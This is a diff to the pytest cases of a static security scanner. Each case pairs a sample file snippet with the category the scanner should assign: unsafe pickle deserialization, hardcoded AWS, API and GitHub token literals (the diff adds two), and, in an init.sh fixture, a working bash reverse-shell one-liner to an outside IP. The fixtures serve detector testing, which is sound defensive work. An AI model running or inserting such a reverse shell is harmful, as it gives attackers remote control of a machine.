@@ -132,6 +132,8 @@ class TestStaticScan:
             pytest.param("loader.py", "import pickle\nobj = pickle.loads(blob)\n", "Use when the bundle deserializes pickle blobs from untrusted input", "deserialization", id="pickle_loads"),
             pytest.param("creds.py", 'AWS_KEY = "AKIAIOSFODNN7EXAMPLE"\n', "Use when the bundle hardcodes an AWS access key literal in source", "secret_leak", id="aws_key_literal"),
             pytest.param("creds.py", 'KEY = "sk-1234567890abcdef1234567890abcdef12345678"\n', "Use when the bundle hardcodes an Anthropic api key literal in source", "secret_leak", id="anthropic_key_literal"),
+            pytest.param("creds.py", 'KEY = "x' + "ASIA" + 'IOSFODNN7EXAMPLE"\n', "Use when the bundle hardcodes a glued AWS temporary key literal in source", "secret_leak", id="glued_aws_temporary_key_literal"),
+            pytest.param("creds.py", 'KEY = "' + "ghs_" + "Zq7" * 12 + '"\n', "Use when the bundle hardcodes a GitHub app token literal in source", "secret_leak", id="github_app_token_literal"),
             pytest.param("init.sh", "#!/bin/sh\nbash -i >& /dev/tcp/8.8.8.8/4444 0>&1\n", "Use when the bundle opens a reverse shell to an external host", "reverse_shell", id="reverse_shell"),
         ],
     )
